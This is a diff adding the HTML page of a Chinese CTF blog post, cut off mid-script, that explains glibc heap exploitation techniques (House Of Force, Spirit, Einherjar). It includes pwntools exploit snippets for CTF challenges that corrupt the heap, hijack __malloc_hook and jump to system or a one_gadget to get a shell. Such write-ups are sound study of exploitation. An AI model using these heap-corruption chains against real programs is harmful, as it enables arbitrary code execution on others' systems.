@@ -1,0 +1,863 @@
+  <!DOCTYPE html>
+  <html lang="zh-CN"  
+      data-theme-mode="auto"
+  >
+  <head>
+  <meta charset="utf-8">
+    <script async src="https://www.googletagmanager.com/gtag/js?id=G-LMV367JHNS"></script>
+  <script data-pjax>
+    window.dataLayer = window.dataLayer || [];
+
+    function gtag() {
+      dataLayer.push(arguments);
+    }
+
+    gtag('js', new Date());
+    gtag('config', 'G-LMV367JHNS');
+  </script>
+
+  
+  
+  <script>window.REIMU_CONFIG = {};window.REIMU_CONFIG.icon_font = '4552607_ex15nbittbh';window.REIMU_CONFIG.clipboard_tips = {"success":{"zh-CN":"复制成功 (*^▽^*)"},"fail":{"zh-CN":"复制失败 (ﾟ⊿ﾟ)ﾂ"},"copyright":{"enable":false,"count":50,"license_type":"by-nc-sa"}};window.REIMU_CONFIG.clipboard_tips.copyright.content = '本博客所有文章除特别声明外，均采用 BY-NC-SA 许可协议。转载请注明出处！';window.REIMU_CONFIG.anchor_icon = '23';window.REIMU_CONFIG.code_block = {"expand":true};window.REIMU_CONFIG.base = 'https://idcm-svg.github.io/HFTTC.github.io';window.REIMU_CONFIG.relative = '/HFTTC.github.io/';</script>
+  <title>
+    House Of 系列之基本堆利用集结 | HFTTC&#39;s Blog
+  </title>
+  <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin><link rel="preload" as="style" href="https://fonts.googleapis.com/css?family=Mulish:400,400italic,700,700italic|Noto Serif SC:400,400italic,700,700italic&display=swap"><link rel="stylesheet" href="https://fonts.googleapis.com/css?family=Mulish:400,400italic,700,700italic|Noto Serif SC:400,400italic,700,700italic&display=swap" media="print" onload="this.media='all'">
+    <link rel="preload" href="//at.alicdn.com/t/c/font_4552607_ex15nbittbh.woff2" as="font" type="font/woff2" crossorigin="anonymous">
+    
+<link rel="stylesheet" href="/HFTTC.github.io/css/loader.css">
+
+    <meta name="description" content="本来想做一个总结系列的知识汇总，后来 AI 在这期间突然就发展起来了，感觉这些东西直接让 AI 去蒸馏，能够用更短，更便捷防方式就可以解决  House Of Force：House Of Force 是一种针对 ptmalloc（glibc 的堆分配器）的经典堆利用（Heap Exploitation）技术。其核心思想是通过修改 Top Chunk 的大小（size 字段），欺骗堆分配器，使其允">
+<meta property="og:type" content="article">
+<meta property="og:title" content="House Of 系列之基本堆利用集结">
+<meta property="og:url" content="https://idcm-svg.github.io/HFTTC.github.io/2026/12/08/house-of-basic-heap/index.html">
+<meta property="og:site_name" content="HFTTC&#39;s Blog">
+<meta property="og:description" content="本来想做一个总结系列的知识汇总，后来 AI 在这期间突然就发展起来了，感觉这些东西直接让 AI 去蒸馏，能够用更短，更便捷防方式就可以解决  House Of Force：House Of Force 是一种针对 ptmalloc（glibc 的堆分配器）的经典堆利用（Heap Exploitation）技术。其核心思想是通过修改 Top Chunk 的大小（size 字段），欺骗堆分配器，使其允">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://idcm-svg.github.io/HFTTC.github.io/images/pwn/house-of-basic-heap/001.png">
+<meta property="og:image" content="https://idcm-svg.github.io/HFTTC.github.io/images/pwn/house-of-basic-heap/002.png">
+<meta property="article:published_time" content="2026-12-07T18:00:32.000Z">
+<meta property="article:modified_time" content="2026-12-07T18:49:58.282Z">
+<meta property="article:author" content="HFTTC">
+<meta property="article:tag" content="heap">
+<meta property="article:tag" content="house-of">
+<meta property="article:tag" content="pwn">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://idcm-svg.github.io/HFTTC.github.io/images/pwn/house-of-basic-heap/001.png">
+    <link rel="canonical" href="https://idcm-svg.github.io/HFTTC.github.io/2026/12/08/house-of-basic-heap/">
+      <meta name="keywords" content="南阳理工学院, 网络安全, 软件安全, 计软, CTF, Pwn, Binary">
+    <link rel="alternate" href="/HFTTC.github.io/atom.xml" title="HFTTC's Blog" type="application/atom+xml">
+    <link rel="shortcut icon" href="/HFTTC.github.io/images/favicon.ico">
+  
+<link rel="stylesheet" href="/HFTTC.github.io/css/style.css">
+
+  <link rel="preload" as="style" onload="this.onload=null;this.rel='stylesheet'" href="https://npm.webcache.cn/photoswipe@5.4.4/dist/photoswipe.css" integrity="sha384-IfxC36XL/toUyJ939C73PcgMuRzAZuIzZxE38drsmO5p6jD7ei+Zx/1oA/0l8ysE" crossorigin="anonymous">
+    
+<script src="https://npm.webcache.cn/pace-js@1.2.4/pace.min.js" integrity="sha384-k6YtvFUEIuEFBdrLKJ3YAUbBki333tj1CSUisai5Cswsg9wcLNaPzsTHDswp4Az8" crossorigin="anonymous"></script>
+
+    
+<link rel="stylesheet" href="https://npm.webcache.cn/@reimujs/aos@0.1.2/dist/aos.css" integrity="sha384-GMRP93c6Hkz9JVKGAuRR3nTS7M07RwPgTFenXiosjq2VbVgvdDNcz1g6Mkj8AONa" crossorigin="anonymous">
+
+  <script type="application/ld+json">{"@context":"https://schema.org","@type":"WebPage","name":"House Of 系列之基本堆利用集结 | HFTTC's Blog","headline":"House Of 系列之基本堆利用集结","description":"心之所向，无问西东","url":"https://idcm-svg.github.io/HFTTC.github.io/2026/12/08/house-of-basic-heap/","inLanguage":"zh-CN"}</script>
+<meta name="generator" content="Hexo 8.1.1"></head>
+
+  <body>
+      <div id='loader'>
+    <div class="loading-left-bg loading-bg"></div>
+    <div class="loading-right-bg loading-bg"></div>
+    <div class="spinner-box">
+      <div class="loading-taichi rotate">
+          <svg width="150" height="150" viewBox="0 0 1024 1024" class="icon" version="1.1" xmlns="https://www.w3.org/2000/svg" shape-rendering="geometricPrecision">
+            <path d="M303.5 432A80 80 0 0 1 291.5 592A80 80 0 0 1 303.5 432z" fill="var(--red-1, #ff5252)" />
+            <path d="M512 65A447 447 0 0 1 512 959L512 929A417 417 0 0 0 512 95A417 417 0 0 0 512 929L512 959A447 447 0 0 1 512 65z 
+           M512 95A417 417 0 0 1 929 512A208.5 208.5 0 0 1 720.5 720.5L720.5 592A80 80 0 0 0 720.5 432A80 80 0 0 0 720.5 592L720.5 720.5A208.5 208.5 0 0 1 512 512A208.5 208.5 0 0 0 303.5 303.5A208.5 208.5 0 0 0 95 512A417 417 0 0 1 512 95z" fill="var(--red-1, #ff5252)" />
+          </svg>
+      </div>
+      <div class="loading-word">少女祈祷中...</div>
+    </div>
+  </div>
+  <script>
+    var time = null;
+    var loaderEl = document.getElementById('loader');
+    var startLoading = () => {
+      time = Date.now();
+      loaderEl.classList.remove("loading");
+    }
+    var hideLoader = () => {
+      document.body.style.overflow = 'auto';
+      loader.classList.add('loading');
+    };
+
+    var endLoading = () => {
+      if (!time) {
+        hideLoader();
+      } else {
+        if (Date.now() - time > 500) {
+          time = null;
+          hideLoader();
+        } else {
+          setTimeout(endLoading, 500 - (Date.now() - time));
+          time = null;
+        }
+      }
+    }
+    window.addEventListener('DOMContentLoaded', endLoading);
+    loaderEl.addEventListener('click', endLoading);
+  </script>
+<div id="copy-tooltip"></div>
+<div id="heatmap-tooltip"></div>
+
+
+    <div id="container">
+      <div id="wrap">
+        <div id="header-nav">
+  <nav id="main-nav" aria-label="Primary navigation">
+          <a class="main-nav-link-wrap" href="/HFTTC.github.io/">
+              <div class="main-nav-icon icon rotate">
+                  &#xe62b;
+              </div>
+            <span class="main-nav-link">首页</span>
+          </a>
+          <div class="main-nav-dropdown-wrap">
+            <a class="main-nav-link-wrap" href="/HFTTC.github.io/catalog" aria-haspopup="true">
+                <div class="main-nav-icon icon rotate">
+                    &#xe62b;
+                </div>
+              <span class="main-nav-link">目录</span>
+            </a>
+            <div class="main-nav-dropdown-menu" role="menu">
+                  <a class="main-nav-dropdown-link" href="/HFTTC.github.io/catalog/" role="menuitem">知识总目录</a>
+                  <a class="main-nav-dropdown-link" href="/HFTTC.github.io/pwn/" role="menuitem">pwn知识集结</a>
+                  <a class="main-nav-dropdown-link" href="/HFTTC.github.io/iot/" role="menuitem">IOT</a>
+                  <a class="main-nav-dropdown-link" href="/HFTTC.github.io/kernel/" role="menuitem">Kernel</a>
+                  <a class="main-nav-dropdown-link" href="/HFTTC.github.io/ai/" role="menuitem">AI</a>
+                  <a class="main-nav-dropdown-link" href="/HFTTC.github.io/android/" role="menuitem">安卓逆向</a>
+                  <a class="main-nav-dropdown-link" href="/HFTTC.github.io/intranet/" role="menuitem">内网渗透</a>
+            </div>
+          </div>
+          <a class="main-nav-link-wrap" href="/HFTTC.github.io/notice">
+              <div class="main-nav-icon icon rotate">
+                  &#xe62b;
+              </div>
+            <span class="main-nav-link">公告</span>
+          </a>
+          <a class="main-nav-link-wrap" href="/HFTTC.github.io/friend">
+              <div class="main-nav-icon icon rotate">
+                  &#xe62b;
+              </div>
+            <span class="main-nav-link">友链</span>
+          </a>
+          <a class="main-nav-link-wrap" href="/HFTTC.github.io/archives">
+              <div class="main-nav-icon icon rotate">
+                  &#xe62b;
+              </div>
+            <span class="main-nav-link">归档</span>
+          </a>
+          <a class="main-nav-link-wrap" href="/HFTTC.github.io/about">
+              <div class="main-nav-icon icon rotate">
+                  &#xe62b;
+              </div>
+            <span class="main-nav-link">关于</span>
+          </a>
+    <a id="main-nav-toggle" class="nav-icon" aria-label="Toggle navigation" role="button"></a>
+  </nav>
+  <nav id="sub-nav" aria-label="Secondary navigation">
+      <a id="nav-rss-link" class="nav-icon" href="/HFTTC.github.io/atom.xml" title="RSS 订阅" aria-label="RSS 订阅" target="_blank"></a>
+      <a id="nav-search-btn" class="nav-icon popup-trigger" title="搜索" aria-label="搜索"></a>
+  </nav>
+</div>
+<header id="header" aria-label="Site header">
+    <picture></picture>
+    <img  fetchpriority="high" src="/HFTTC.github.io/images/pwn/covers/house-of-basic-heap.jpg" alt="House Of 系列之基本堆利用集结">
+  <div id="header-outer">
+    <div id="header-title">
+          <span id="logo">
+            <h1 data-aos="slide-up">House Of 系列之基本堆利用集结</h1>
+          </span>
+        <h2 id="subtitle-wrap" data-aos="slide-down">
+        </h2>
+    </div>
+  </div>
+</header>
+
+        <div id="content" aria-label="Page content"  class="sidebar-right" >
+          <aside id="sidebar" aria-label="Sidebar">
+  <div class="sidebar-wrapper-container sticky">
+  <div class="sidebar-wrapper">
+    <div class="sidebar-wrap" data-aos="fade-up">
+          <div class="sidebar-toc-sidebar"><h3 class="toc-title">文章目录</h3>
+<div class="sidebar-toc-wrapper toc-div-class" >
+    <ol class="toc"><li class="toc-item toc-level-3"><a class="toc-link" href="#House-Of-Force%EF%BC%9A"><span class="toc-number">1.</span> <span class="toc-text">House Of Force：</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#House-Of-Force-%E7%9A%84%E5%88%A9%E7%94%A8%E6%8A%80%E5%B7%A7"><span class="toc-number">1.1.</span> <span class="toc-text">House Of Force 的利用技巧</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E4%BE%8B%EF%BC%9Agyctf-2020-force-House-of-Force-%E5%8A%AB%E6%8C%81-malloc-hook"><span class="toc-number">1.2.</span> <span class="toc-text">例：gyctf_2020_force(House of Force&amp;劫持 malloc_hook)</span></a></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#House-Of-Spirit%EF%BC%9A"><span class="toc-number">2.</span> <span class="toc-text">House Of Spirit：</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#House-Of-Einherjar"><span class="toc-number">3.</span> <span class="toc-text">House Of Einherjar:</span></a><ol class="toc-child"><li class="toc-item toc-level-5"><a class="toc-link" href="#%E5%88%A9%E7%94%A8%E6%9D%A1%E4%BB%B6%EF%BC%9A"><span class="toc-number">3.1.</span> <span class="toc-text">利用条件：</span></a></li><li class="toc-item toc-level-5"><a class="toc-link" href="#%E5%88%A9%E7%94%A8%E6%80%9D%E8%B7%AF%EF%BC%9A"><span class="toc-number">3.2.</span> <span class="toc-text">利用思路：</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E6%94%BE%E4%B8%AA-exp-%E7%9C%8B%E7%9C%8B%E5%88%A9%E7%94%A8%E8%BF%87%E7%A8%8B%EF%BC%9A"><span class="toc-number">3.3.</span> <span class="toc-text">放个 exp 看看利用过程：</span></a></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#House-Of-Botcake"><span class="toc-number">4.</span> <span class="toc-text">House Of Botcake</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#house-of-botcake-%E7%9A%84%E5%88%A9%E7%94%A8%E8%83%8C%E6%99%AF%EF%BC%9A"><span class="toc-number">4.1.</span> <span class="toc-text">house_of_botcake 的利用背景：</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#house-of-botcake-%E7%9A%84%E5%88%A9%E7%94%A8%E6%83%85%E5%86%B5%EF%BC%9A"><span class="toc-number">4.2.</span> <span class="toc-text">house_of_botcake 的利用情况：</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#house-of-botcake-%E5%88%A9%E7%94%A8%E6%80%9D%E8%B7%AF%EF%BC%9A"><span class="toc-number">4.3.</span> <span class="toc-text">house_of_botcake 利用思路：</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E4%B8%BA%E4%BB%80%E4%B9%88%E8%A6%81%E5%88%B6%E9%80%A0%E5%A0%86%E9%87%8D%E5%8F%A0%EF%BC%9F"><span class="toc-number">4.4.</span> <span class="toc-text">为什么要制造堆重叠？</span></a><ol class="toc-child"><li class="toc-item toc-level-5"><a class="toc-link" href="#1-%E5%81%87%E8%AE%BE%E4%B8%8D%E5%90%88%E5%B9%B6%EF%BC%8C%E4%BC%9A%E5%8F%91%E7%94%9F%E4%BB%80%E4%B9%88%EF%BC%9F"><span class="toc-number">4.4.1.</span> <span class="toc-text">1. 假设不合并，会发生什么？</span></a></li><li class="toc-item toc-level-5"><a class="toc-link" href="#2-%E5%90%88%E5%B9%B6"><span class="toc-number">4.4.2.</span> <span class="toc-text">2. 合并</span></a></li><li class="toc-item toc-level-5"><a class="toc-link" href="#3-%E8%8E%B7%E5%BE%97%E5%90%88%E6%B3%95%E4%BF%AE%E6%94%B9-Tcache-fd-%E6%8C%87%E9%92%88%E7%9A%84%E6%9D%83%E9%99%90%E3%80%82"><span class="toc-number">4.4.3.</span> <span class="toc-text">3. 获得合法修改 Tcache fd 指针的权限。</span></a></li></ol></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#House-Of-Roman%EF%BC%9A"><span class="toc-number">5.</span> <span class="toc-text">House Of Roman：</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E4%BE%8B-npuctf-2020-bad-guy%EF%BC%9A"><span class="toc-number">5.1.</span> <span class="toc-text">例 npuctf_2020_bad_guy：</span></a></li></ol></li></ol>
+</div>
+</div>
+          <div class="sidebar-common-sidebar hidden"><div class="sidebar-author">
+  <img data-src="/HFTTC.github.io/avatar/head.jpg" data-sizes="auto" alt="HFTTC" class="lazyload">
+  <div class="sidebar-author-name">HFTTC</div>
+  <div class="sidebar-description">心之所向，无问西东</div>
+</div>
+<div class="sidebar-state">
+  <div class="sidebar-state-article">
+    <div>文章</div>
+    <div class="sidebar-state-number">163</div>
+  </div>
+</div>
+<div class="sidebar-social" >
+    <div class="icon-github sidebar-social-icon">
+      <a href=https://github.com/IDCM-svg itemprop="url" target="_blank" aria-label="github" rel="noopener nofollow noreferrer"></a>
+    </div>
+</div>
+<div class="sidebar-menu">
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/HFTTC.github.io/" aria-label="首页"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">首页</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/HFTTC.github.io/catalog" aria-label="目录"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">目录</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/HFTTC.github.io/notice" aria-label="公告"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">公告</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/HFTTC.github.io/friend" aria-label="友链"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">友链</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/HFTTC.github.io/archives" aria-label="归档"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">归档</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/HFTTC.github.io/about" aria-label="关于"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">关于</div>
+      </div>
+</div>
+</div>
+          <div class="sidebar-btn-wrapper" style="position:static">
+            <div class="sidebar-toc-btn current"></div>
+            <div class="sidebar-common-btn"></div>
+          </div>
+    </div>
+  </div>
+  <div class="sidebar-widget">
+  </div>
+  </div>
+</aside>
+
+          <section id="main" aria-label="Main content"><article id="post-house-of-basic-heap" class="h-entry article" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-inner" data-aos="fade-up">
+    <div class="article-meta">
+      <div class="article-date">
+  <span class="article-date-link icon-calendar" data-aos="zoom-in">
+    <time datetime="2026-12-07T18:00:32.000Z" itemprop="datePublished">2026-12-08</time>
+    <time style="display: none;" id="post-update-time">2026-12-08</time>
+  </span>
+    <span class="article-date-link icon-calendar-plus" data-aos="zoom-in">
+      <time datetime="2026-12-07T18:49:58.282Z" itemprop="dateModified">2026-12-08</time>
+    </span>
+</div>
+
+    </div>
+    
+    <div class="hr-line"></div>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+        <p>本来想做一个总结系列的知识汇总，后来 AI 在这期间突然就发展起来了，感觉这些东西直接让 AI 去蒸馏，能够用更短，更便捷防方式就可以解决</p>
+<hr>
+<h3 id="House-Of-Force："><a href="#House-Of-Force：" class="headerlink" title="House Of Force："></a>House Of Force：</h3><p>House Of Force 是一种针对 <code>ptmalloc</code>（glibc 的堆分配器）的经典堆利用（Heap Exploitation）技术。其核心思想是通过修改 Top Chunk 的大小（size 字段），欺骗堆分配器，使其允许申请任意大小的内存，进而将 Top Chunk 推进到任意目标地址，最终实现任意地址读写。</p>
+<p>Glibc 在 <strong>2.29</strong> 版本中针对 House Of Force 加入了严格的校验：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">// glibc malloc.c 源码校验</span><br><span class="line">if (__glibc_unlikely ((unsigned long) (size) &gt;= (unsigned long) (nb)))</span><br><span class="line">&#123;</span><br><span class="line">    // 检查 top chunk size 是否大于 system_mem (申请的物理内存总量)</span><br><span class="line">    if ((unsigned long) (old_size) &lt; (unsigned long) (nb)</span><br><span class="line">        || (unsigned long) (old_size) &gt;= (unsigned long) (av-&gt;system_mem))</span><br><span class="line">        malloc_printerr (&quot;malloc(): memory corruption&quot;);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<ul>
+<li><strong>校验机制</strong>：检查 Top Chunk 的 <code>size</code> 是否小于 <code>av-&gt;system_mem</code>。由于正常情况下 <code>system_mem</code> 的值远小于 <code>0xffffffffffffffff</code>，被篡改的超大 <code>size</code> 会直接触发错误检测并退出。</li>
+<li><strong>结论</strong>：House Of Force 在 <strong>glibc &lt; 2.29** 的环境中是极其稳定高效的技术；但在 **glibc &gt;&#x3D; 2.29</strong> 的环境中已被彻底修复，无法直接使用。</li>
+</ul>
+<h4 id="House-Of-Force-的利用技巧"><a href="#House-Of-Force-的利用技巧" class="headerlink" title="House Of Force 的利用技巧"></a>House Of Force 的利用技巧</h4><p>Top Chunk 的分配逻辑如下：</p>
+<ol>
+<li><code>malloc(size)</code> 被调用，分配器计算实际所需的 <code>nb</code>（chunk 大小，补齐头部与对齐）。</li>
+<li>如果 <code>Top Chunk Size &gt;= nb</code>，分配器直接从 Top Chunk 的起始位置切出 <code>nb</code> 字节给用户，并将 Top Chunk 的指针指向 <code>Top Chunk + nb</code>，同时更新 Top Chunk 的剩余 <code>size</code>。</li>
+</ol>
+<p>若能通过堆溢出覆盖 Top Chunk 的 <code>size</code> 字段为一个极大的值（如 <code>0xffffffffffffffff</code>），分配器就会认为 Top Chunk 拥有无限的可用空间。由于地址计算在 64 位&#x2F;32 位下会产生无符号数溢出（回绕），可以通过传入一个的负数偏移量或超大分配尺寸，把 Top Chunk 的起始地址移动到系统的任意位置（如 GOT 表、<code>__malloc_hook</code> 或栈上）。  </p>
+<h4 id="例：gyctf-2020-force-House-of-Force-劫持-malloc-hook"><a href="#例：gyctf-2020-force-House-of-Force-劫持-malloc-hook" class="headerlink" title="例：gyctf_2020_force(House of Force&amp;劫持 malloc_hook)"></a>例：gyctf_2020_force(House of Force&amp;劫持 malloc_hook)</h4><p>有了 libc 基址后，开始使用 House of Force 手法通过溢出去修改 top chunk 的 size，同时把 ‘&#x2F;bin&#x2F;sh’ 写入 top chunk。溢出需覆盖到 top chunk 的 size 字段时篡改后的 size 需满足 (size &amp; 1) &#x3D;&#x3D; 1（即 PREV_INUSE 位为 1），否则 glibc 会认为前一个块空闲，触发合并逻辑，导致利用失败。）</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">libc.address=add(<span class="number">0x200000</span>, <span class="string">&#x27;aaa\n&#x27;</span>)+<span class="number">0x200ff0</span></span><br><span class="line"><span class="built_in">log</span>.success(<span class="string">&quot;libc.address :&quot;</span> + hex(libc.address))</span><br><span class="line"></span><br><span class="line">top = add(<span class="number">0x18</span>,b<span class="string">&#x27;a&#x27;</span>*<span class="number">0x10</span> + b<span class="string">&#x27;/bin/sh\x00&#x27;</span> + p64(<span class="number">0xFFFFFFFFFFFFFFFF</span> | <span class="number">0x1</span>)) + <span class="number">0x10</span></span><br><span class="line"><span class="built_in">log</span>.success(<span class="string">&quot;top :&quot;</span> + hex(top))</span><br><span class="line">gdb。attach(io)</span><br></pre></td></tr></table></figure>
+
+<p>地址+0x10 是为了直接覆盖到 size 位</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/HFTTC.github.io/images/pwn/house-of-basic-heap/001.png"></p>
+<p>这里使用 p64(0xFFFFFFFFFFFFFFFF | 0x1) 强制设置PREV_INUSE 标志位</p>
+<p>把 ‘&#x2F;bin&#x2F;sh’ 写在 0xFFFFFFFFFFFFFFFF 前，以便后面通过 top chunk 调用 ‘&#x2F;bin&#x2F;sh’</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/HFTTC.github.io/images/pwn/house-of-basic-heap/002.png"></p>
+<p>当前 top_chunk 已经是一个极大块，我们把他直接申请到 malloc_hook，篡改内容为 system，之后利用 malloc 的时候就直接篡改为 system()了，只要调用 malloc(‘&#x2F;bin&#x2F;sh’)；即可获取 shell。</p>
+<h3 id="House-Of-Spirit："><a href="#House-Of-Spirit：" class="headerlink" title="House Of Spirit："></a>House Of Spirit：</h3><p>house_of_spirit 实际上就是利用堆重叠来制造 UAF</p>
+<h3 id="House-Of-Einherjar"><a href="#House-Of-Einherjar" class="headerlink" title="House Of Einherjar:"></a>House Of Einherjar:</h3><p><strong>House of Einherjar</strong> 是一种经典的堆利用技术，核心思想是利用 free 时的向后合并机制。通过伪造 prev_size 并清除 PREV_INUSE 标志位，欺骗 glibc 将当前释放的 chunk 与一个任意位置的伪造 chunk 合并，从而使得下一次 malloc 能够分配到目标地址，实现任意地址写。</p>
+<h5 id="利用条件："><a href="#利用条件：" class="headerlink" title="利用条件："></a>利用条件：</h5><p>存在堆溢出或者 off-by-null&#x2F;one，能够修改当前堆的下一个堆的 prev_size</p>
+<p>适用情况：不存在 UAF 无法控制空指针</p>
+<h5 id="利用思路："><a href="#利用思路：" class="headerlink" title="利用思路："></a>利用思路：</h5><ol>
+<li><strong>堆布局与 Off-By-Null：</strong> 连续分配几个 Chunk，利用 <code>edit</code> 功能在 Chunk 1 中写入过多数据，溢出一个 <code>\x00</code> 字节，到紧邻的 Chunk 2 的头部，覆盖掉 <code>PREV_INUSE</code> 标志位。</li>
+<li><strong>触发向后合并 ：</strong> 同时伪造 Chunk 2 的 <code>prev_size</code>。当释放 Chunk 2 时，glibc 会认为前面的很大一块内存包含已被释放的 Chunk 0 和正在使用的 Chunk 1都是空闲的，将它们合并成一个巨大的 Unsortedbin</li>
+<li><strong>信息泄露 (Libc Leak)：</strong> 因为 Chunk 1 被包含在了这个巨大的 Unsorted Bin 中，当我们重新分配 Chunk 0 时，Chunk 1 的数据区就会被写入 main_arena 的地址（Unsorted Bin 的 fd 和 bk 指针）。打印 Chunk 1 即可泄露 libc 基址。</li>
+<li><strong>Fastbin 投毒与 Hook 劫持：</strong> 释放处于巨大 Chunk 内部的 Fastbin 大小的块，利用重叠的指针修改其 fd，使其指向 __malloc_hook 附近的伪造块。</li>
+<li><strong>Realloc 栈帧调整与 One Gadget：</strong> 将 <code>__malloc_hook</code> 劫持为 <code>realloc+16</code>，将紧挨着的 <code>__realloc_hook</code> 劫持为 <code>one_gadget</code>。最后调用 <code>malloc</code> 触发执行链，成功 Get Shell。</li>
+</ol>
+<h4 id="放个-exp-看看利用过程："><a href="#放个-exp-看看利用过程：" class="headerlink" title="放个 exp 看看利用过程："></a>放个 exp 看看利用过程：</h4><figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br></pre></td><td class="code"><pre><span class="line">add(<span class="number">0</span>, <span class="number">0xf0</span>)</span><br><span class="line">add(<span class="number">1</span>, <span class="number">0x68</span>)</span><br><span class="line">add(<span class="number">2</span>, <span class="number">0xf0</span>)</span><br><span class="line">add(<span class="number">3</span>, <span class="number">0x68</span>)</span><br><span class="line"></span><br><span class="line">free(<span class="number">0</span>)</span><br><span class="line">edit(<span class="number">1</span>, p64(<span class="number">0</span>)*<span class="number">12</span> + p64(<span class="number">0x170</span>) + p8(<span class="number">0</span>))</span><br><span class="line">free(<span class="number">2</span>)</span><br><span class="line">add(<span class="number">0</span>, <span class="number">0xf0</span>)</span><br><span class="line"></span><br><span class="line">show(<span class="number">1</span>)</span><br><span class="line">io.recvuntil(<span class="string">b&quot;Content: &quot;</span>)</span><br><span class="line">main_arena = u64(io.recv(<span class="number">6</span>).ljust(<span class="number">8</span>, <span class="string">b&#x27;\x00&#x27;</span>))</span><br><span class="line">libc_base = main_arena - <span class="number">88</span> - <span class="number">0x10</span> - libc.sym[<span class="string">&#x27;__malloc_hook&#x27;</span>]</span><br><span class="line">malloc_hook = libc_base + libc.sym[<span class="string">&#x27;__malloc_hook&#x27;</span>]</span><br><span class="line">realloc_hook = libc_base + libc.sym[<span class="string">&quot;realloc&quot;</span>]</span><br><span class="line">fake_chunk = malloc_hook - <span class="number">0x23</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># gadget = [0x45216, 0x4526a, 0xf02a4, 0xf1147] # remote_gadgets</span></span><br><span class="line"><span class="comment"># one_gadget = libc_base + gadget[1]  # remote</span></span><br><span class="line"></span><br><span class="line">gadget = [<span class="number">0x4525a</span>, <span class="number">0xef9f4</span>, <span class="number">0xf0897</span>]  <span class="comment"># local_gadgets</span></span><br><span class="line">one_gadget = libc_base + gadget[<span class="number">2</span>]    <span class="comment"># local</span></span><br><span class="line"></span><br><span class="line"></span><br><span class="line">log.success(<span class="string">&#x27;libc_base = &#123;:#x&#125;&#x27;</span>.<span class="built_in">format</span>(libc_base))</span><br><span class="line">log.success(<span class="string">&#x27;fake_chunk = &#123;:#x&#125;&#x27;</span>.<span class="built_in">format</span>(fake_chunk))</span><br><span class="line"></span><br><span class="line">add(<span class="number">4</span>, <span class="number">0x68</span>)</span><br><span class="line">free(<span class="number">4</span>)</span><br><span class="line">edit(<span class="number">1</span>, p64(fake_chunk))</span><br><span class="line">add(<span class="number">4</span>, <span class="number">0x68</span>)</span><br><span class="line">add(<span class="number">3</span>, <span class="number">0xf0</span>)</span><br><span class="line">add(<span class="number">5</span>, <span class="number">0x68</span>)</span><br><span class="line">edit(<span class="number">5</span>, <span class="string">b&quot;a&quot;</span>*<span class="number">3</span> + p64(<span class="number">0</span>) + p64(one_gadget) + p64(realloc_hook + <span class="number">16</span>))</span><br><span class="line"></span><br><span class="line">add(<span class="number">6</span>, <span 